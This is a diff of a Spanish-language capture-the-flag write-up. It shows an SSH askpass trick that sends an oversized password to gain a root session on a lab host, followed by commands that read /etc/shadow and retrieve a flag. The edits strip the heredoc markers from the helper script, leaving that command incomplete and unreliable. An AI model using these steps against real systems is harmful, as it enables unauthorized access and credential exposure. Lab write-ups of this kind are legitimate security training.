@@ -172,10 +172,10 @@ La salida en modo verbose revela la causa del fallo: sshpass interpreta el segun
 OpenSSH 8.4 y versiones posteriores permiten delegar la contraseña en un programa auxiliar (*askpass*) que el cliente invoca en **cada** petición de contraseña, incluidos los reprompts:
 
 <pre class="term-log">
-<span class="cmd">$ cat > /tmp/ask.sh &lt;&lt;'EOF'
+<span class="cmd">$ cat > /tmp/ask.sh
 #!/bin/sh
 python3 -c "print('N'*600)"
-EOF</span>
+</span>
 <span class="cmd">$ chmod +x /tmp/ask.sh</span>
 
 <span class="cmd">$ SSH_ASKPASS=/tmp/ask.sh SSH_ASKPASS_REQUIRE=force setsid -w ssh -o PubkeyAuthentication=no -o NumberOfPasswordPrompts=3 root@10.0.2.15</span>
@@ -204,7 +204,7 @@ La sesión se concede en el segundo prompt: el `Permission denied` inicial forma
 ## Post-explotación — Enumeración del host y flag de usuario
 
 <pre class="term-log">
-<span class="cmd">eltemplodeshole:~# grep -E 'root|shole|marylin' /etc/shadow</span>
+<span class="cmd">eltemplodeshole:~# grep -E 'root|shole' /etc/shadow</span>
 <span class="hl">root:*::0:::::</span>
 shole:*:20764:0:99999:7:::
 
@@ -231,7 +231,7 @@ drwxr-xr-x    1 root     root          4096 Nov 10 00:41 ..
 <span class="hl-green">THL{sh0l3_h3r...}</span>
 </pre>
 
-La entrada `root:*` en `/etc/shadow` constituye la evidencia directa del mecanismo explotado. La flag de usuario se localiza en `/home/shole/user.txt`. Junto a ella, `shole.jpg` presenta un tamaño de 2.951.657 bytes, anómalo para una imagen JPEG y sospechoso de contener datos ocultos. No existe cuenta `marylin` en el host; en su lugar figura `authsource`, con hash SHA-512 (`$6$`) válido.
+La entrada `root:*` en `/etc/shadow` constituye la evidencia directa del mecanismo explotado. La flag de usuario se localiza en `/home/shole/user.txt`. Junto a ella, `shole.jpg` presenta un tamaño de 2.951.657 bytes, anómalo para una imagen JPEG y sospechoso de contener datos ocultos.
 
 <pre class="term-log">
 <span class="cmd">eltemplodeshole:~# netstat -tlnp</span>
